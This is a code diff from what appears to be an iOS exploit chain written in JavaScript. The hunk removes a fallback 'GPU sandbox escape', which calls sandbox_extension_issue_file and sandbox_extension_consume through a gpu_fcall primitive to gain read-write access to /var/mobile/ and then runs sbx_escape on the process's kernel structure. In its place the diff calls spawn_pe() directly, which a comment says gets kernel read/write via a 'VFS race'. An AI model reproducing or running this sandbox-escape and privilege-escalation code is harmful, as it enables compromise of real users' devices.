@@ -8334,55 +8334,14 @@
       LOG("[DIAG] main flow: spawn_pe() threw: " + e);
     }
   } else {
-    // XPC OOL race failed — try lara-style GPU sandbox escape instead
-    LOG("[SBX] XPC OOL race failed, attempting lara-style GPU sandbox escape...");
-    // Quick test: try sandbox_extension_issue_file via gpu_fcall
+    // XPC OOL race failed — proceed directly to spawn_pe
+    // pe_main.js handles its own kernel R/W via VFS race, no need for find_our_proc
+    LOG("[SBX] XPC OOL race failed, proceeding directly to spawn_pe()");
     try {
-      LOG("[SBX] testing sandbox_extension_issue_file via gpu_fcall...");
-      let seif = func_resolve("sandbox_extension_issue_file");
-      if (seif != 0n) {
-        let rw_cstr = get_cstring("com.apple.app-sandbox.read-write");
-        let path_cstr = get_cstring("/var/mobile/");
-        let ext = gpu_fcall(seif, rw_cstr, path_cstr, 0n, 0n);
-        LOG("[SBX] sandbox_extension_issue_file returned: " + ext.hex());
-        if (ext != 0n && ext != 0xFFFFFFFFFFFFFFFFn) {
-          let sec = func_resolve("sandbox_extension_consume");
-          let ret = gpu_fcall(sec, ext);
-          LOG("[SBX] sandbox_extension_consume returned: " + ret.hex());
-          if (ret == 0n) {
-            LOG("[SBX] SANDBOX ESCAPED via sandbox_extension_issue_file!");
-            let our_proc = find_our_proc();
-            if (is_kernel_addr(our_proc)) { sbx_escape(our_proc); }
-          }
-        }
-      } else {
-        LOG("[SBX] sandbox_extension_issue_file symbol not found");
-      }
-    } catch(e) { LOG("[SBX] sandbox_extension_issue_file test threw: " + e); }
-    let our_proc = find_our_proc();
-    if (is_kernel_addr(our_proc)) {
-      globalThis.our_proc_global = our_proc; // Save for pe_main
-      let sbx_ok = sbx_escape(our_proc);
-      if (sbx_ok) {
-        LOG("[SBX] sandbox escape succeeded via GPU r/w, proceeding to spawn_pe()");
-        try {
-          spawn_pe();
-          LOG("[DIAG] spawn_pe() returned normally after SBX escape");
-        } catch(e) {
-          LOG("[DIAG] spawn_pe() threw after SBX escape: " + e);
-        }
-      } else {
-        LOG("[SBX] sandbox escape failed");
-      }
-    } else {
-      LOG("[SBX] could not find our proc, skipping GPU sandbox escape");
-      LOG("[SBX] proceeding to spawn_pe() — pe_main will establish kernel R/W via VFS race");
-      try {
-        spawn_pe();
-        LOG("[DIAG] spawn_pe() returned normally (no our_proc)");
-      } catch(e) {
-        LOG("[DIAG] spawn_pe() threw (no our_proc): " + e);
-      }
+      spawn_pe();
+      LOG("[DIAG] spawn_pe() returned normally (fallback path)");
+    } catch(e) {
+      LOG("[DIAG] spawn_pe() threw (fallback path): " + e);
     }
   }
   LOG("[DIAG] main flow: about to cancel remaker_connection");
